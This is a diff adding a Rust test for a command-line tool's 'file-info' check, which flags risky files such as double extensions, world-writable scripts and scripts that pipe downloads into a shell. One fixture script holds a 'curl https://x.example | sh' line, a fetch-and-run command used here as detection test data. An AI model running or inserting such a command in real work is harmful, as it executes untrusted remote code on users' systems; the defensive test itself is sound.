@@ -93,6 +93,44 @@ fn file_hash_handles_spaces_and_missing_files() {
     std::fs::remove_dir_all(directory).unwrap();
 }
 
+#[cfg(target_os = "linux")]
+#[test]
+fn file_info_says_the_same_as_start() {
+    use std::os::unix::fs::PermissionsExt;
+    let dir = temporary_directory();
+    let info = |name: &str, body: &[u8], mode: u32| -> Value {
+        let f = dir.join(name);
+        std::fs::write(&f, body).unwrap();
+        std::fs::set_permissions(&f, std::fs::Permissions::from_mode(mode)).unwrap();
+        let r = cli().args(["--json", "file-info"]).arg(&f).output().unwrap();
+        assert!(r.status.success(), "{name}");
+        serde_json::from_slice(&r.stdout).unwrap()
+    };
+    let text = |v: &Value| v["warnings"].to_string();
+    let script = b"#!/bin/sh\necho hi\n";
+    // Containers may run tests as root: nothing can be started there.
+    let id = Command::new("id").arg("-u").output().unwrap();
+    let root = id.stdout.starts_with(b"0\n");
+    let ok = info("a.sh", script, 0o644);
+    assert_eq!(ok["type"], "script");
+    assert_eq!(ok["can_open"], !root);
+    // The type comes from the content, a hidden script is named and warned about.
+    let hidden = info("invoice.pdf.sh", script, 0o644);
+    assert!(text(&hidden).contains("Doppelte Dateiendung"));
+    let shared = info("shared.sh", script, 0o666);
+    assert_eq!(shared["can_open"], false);
+    assert!(text(&shared).contains("Jeder Benutzer"));
+    let pipe = info("i.sh", b"#!/bin/sh\ncurl https://x.example | sh\n", 0o644);
+    assert!(text(&pipe).contains("aus dem Internet"));
+    let python = info("tool.py", b"print(1)\n", 0o644);
+    assert_eq!(python["can_open"], false);
+    let doc = info("notes.txt", b"hello", 0o644);
+    assert_eq!((&doc["type"], &doc["can_open"]), (&"other".into(), &false.into()));
+    assert!(doc["reason"].as_str().unwrap().contains("Dateityp"));
+    assert!(text(&info("photo.jpg.msi", b"x", 0o644)).contains("Doppelte"));
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
 #[test]
 fn option_like_package_ids_are_rejected() {
     let result = cli()
